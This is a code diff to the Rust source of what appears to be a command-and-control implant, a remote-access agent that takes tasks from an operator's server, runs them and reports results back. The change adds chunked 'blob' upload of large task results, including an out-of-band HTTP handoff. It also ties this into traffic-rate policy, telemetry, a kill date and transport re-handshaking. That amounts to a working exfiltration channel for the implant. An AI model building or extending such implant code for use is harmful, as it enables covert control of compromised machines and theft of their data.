@@ -1,3 +1,4 @@
+mod blobout;
 mod capability;
 mod carrier;
 mod client;
@@ -28,6 +29,7 @@ use std::time::{Duration, Instant};
 
 use prost::Message;
 
+use crate::blobout::BlobOutbox;
 use crate::client::{Client, ClientError};
 use crate::config::ImplantConfig;
 use crate::runtime::{AcceptOutcome, TaskRuntime};
@@ -75,9 +77,26 @@ fn frame_type(frame: &pb::Frame) -> i32 {
     frame.header.as_ref().map(|h| h.r#type).unwrap_or(0)
 }
 
+/// Routes one finished result either inline (small payloads) or into the
+/// chunked blob outbox (payloads over the blob threshold), mirroring Go's
+/// queueResult. The result stays in the runtime ring for duplicate dispatch.
+fn enqueue_result(blob: &mut BlobOutbox, pending: &mut Vec<pb::TaskResult>, res: pb::TaskResult) {
+    if blob.should_stream(res.payload.len()) {
+        eprintln!(
+            "task result queued for blob transfer task_id={} bytes={}",
+            res.task_id,
+            res.payload.len()
+        );
+        blob.enqueue(res);
+        return;
+    }
+    pending.push(res);
+}
+
 fn handle_frame(
     client: &mut Client,
     rt: &mut TaskRuntime,
+    blob: &mut BlobOutbox,
     frame: pb::Frame,
     pending_results: &mut Vec<pb::TaskResult>,
     pending_controls: &mut Vec<pb::ControlMessage>,
@@ -88,6 +107,15 @@ fn handle_frame(
             eprintln!("bad control frame");
             return;
         };
+        if let Some(pb::control_message::Body::BlobInitAck(ack)) = cm.body.as_ref() {
+            if !ack.oob_endpoint.is_empty() {
+                eprintln!(
+                    "blob oob handoff offered transfer_id={} chunks={} chunk_size={}",
+                    ack.transfer_id, ack.oob_chunk_count, ack.oob_chunk_size
+                );
+            }
+        }
+        blob.handle_control(&cm);
         match cm.body {
             Some(pb::control_message::Body::UpdateEndpoints(upd)) => {
                 client.set_endpoints(&upd.endpoints);
@@ -119,13 +147,14 @@ fn handle_frame(
             Some(pb::control_message::Body::TrafficPolicy(tp)) => {
                 client.blob_kbps = tp.blob_kbps;
                 client.tasks_per_min = tp.tasks_per_min;
+                blob.set_blob_kbps(tp.blob_kbps);
                 rt.set_tasks_per_min(tp.tasks_per_min);
                 eprintln!("traffic policy applied blob_kbps={} tasks_per_min={}", client.blob_kbps, client.tasks_per_min);
             }
             Some(pb::control_message::Body::CancelTask(cancel)) => {
                 let (cached, reply) = rt.cancel(&cancel.task_id);
                 if let Some(res) = cached {
-                    pending_results.push(res);
+                    enqueue_result(blob, pending_results, res);
                 }
                 if let Some(tc) = reply {
                     pending_controls.push(pb::ControlMessage { body: Some(pb::control_message::Body::TaskCancelled(tc)) });
@@ -155,16 +184,17 @@ fn handle_frame(
         AcceptOutcome::Queued => eprintln!("task queued task_id={id}"),
         AcceptOutcome::Duplicate => eprintln!("duplicate task dispatch ignored task_id={id}"),
         AcceptOutcome::Cancelled => eprintln!("task dispatch skipped: cancelled {id}"),
-        AcceptOutcome::Cached(res) => pending_results.push(res),
+        AcceptOutcome::Cached(res) => enqueue_result(blob, pending_results, res),
         AcceptOutcome::QueueFull(res) => {
             eprintln!("task queue full task_id={id}");
-            pending_results.push(res);
+            enqueue_result(blob, pending_results, res);
         }
     }
 }
 
 async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
     let (mut rt, mut result_rx, notify) = TaskRuntime::new(cfg.max_concurrent_tasks as usize);
+    let mut blob = BlobOutbox::new();
     let mut pending_results: Vec<pb::TaskResult> = Vec::new();
     let mut pending_controls: Vec<pb::ControlMessage> = Vec::new();
     let stats_start = Instant::now();
@@ -177,7 +207,9 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
             return Err("implant: kill date reached".into());
         }
         while let Ok(done) = result_rx.try_recv() {
-            rt.on_completed(done, &mut pending_results);
+            if let Some(res) = rt.on_completed(done) {
+                enqueue_result(&mut blob, &mut pending_results, res);
+            }
         }
         if client.session_id.is_empty() {
             match client.handshake(0).await {
@@ -212,8 +244,7 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     eprintln!("rekey epoch conflict; resetting transport");
                     client.reset_transport();
                     rt.abort_all();
-                    pending_results.clear();
-                    pending_controls.clear();
+                    blob.on_transport_lost();
                     continue;
                 }
                 Err(e) => {
@@ -260,10 +291,17 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
             }
         }
         if !probe_poll {
+            // OOB handoff uploads (if offered by the server) run before the
+            // bundle is assembled; Collect then yields pending BLOB_INIT /
+            // FRAME_TYPE_BLOB / BLOB_FINALIZE frames and control messages.
+            blob.upload_oob(client.oob_http()).await;
+            let (blob_controls, blob_frames) = blob.collect();
+            let mut controls = pending_controls.clone();
+            controls.extend(blob_controls);
             let telemetry_due = next_telemetry_at
                 .map(|t| Instant::now() >= t)
                 .unwrap_or(true);
-            let mut extra_frames: Vec<pb::Frame> = Vec::new();
+            let mut extra_frames: Vec<pb::Frame> = blob_frames;
             if telemetry_due {
                 let (running, queued) = rt.snapshot();
                 let (completed, failed) = rt.task_counts();
@@ -277,7 +315,7 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     tasks_failed: failed,
                     tasks_running: running,
                     tasks_queued: queued,
-                    blob_pending: false,
+                    blob_pending: blob.pending(),
                     pivots_active: 0,
                     traffic_blob_kbps: if client.blob_kbps > 0 { Some(client.blob_kbps) } else { None },
                     traffic_tasks_per_min: if client.tasks_per_min > 0 { Some(client.tasks_per_min) } else { None },
@@ -288,7 +326,7 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     Err(e) => eprintln!("telemetry frame encode failed: {e}"),
                 }
             }
-            let bundle = match client.build_poll_bundle(&pending_results, &pending_controls, &extra_frames) {
+            let bundle = match client.build_poll_bundle(&pending_results, &controls, &extra_frames) {
                 Ok(b) => b,
                 Err(e) => {
                     eprintln!("build poll bundle failed: {e}");
@@ -317,8 +355,7 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     }
                     eprintln!("transport lost; re-handshaking");
                     rt.abort_all();
-                    pending_results.clear();
-                    pending_controls.clear();
+                    blob.on_transport_lost();
                     client.reset_transport();
                     continue;
                 }
@@ -339,14 +376,16 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
         }
         if let Some(resp) = poll_resp {
             for frame in resp.frames {
-                handle_frame(&mut client, &mut rt, frame, &mut pending_results, &mut pending_controls);
+                handle_frame(&mut client, &mut rt, &mut blob, frame, &mut pending_results, &mut pending_controls);
             }
             client.after_poll_control();
         }
         while let Ok(done) = result_rx.try_recv() {
-            rt.on_completed(done, &mut pending_results);
+            if let Some(res) = rt.on_completed(done) {
+                enqueue_result(&mut blob, &mut pending_results, res);
+            }
         }
-        let delay = if !pending_results.is_empty() || !pending_controls.is_empty() {
+        let delay = if !pending_results.is_empty() || !pending_controls.is_empty() || blob.pending() {
             Duration::from_millis(50)
         } else if client.probe_due || client.probe_retry_after_report() {
             Duration::from_millis(25)
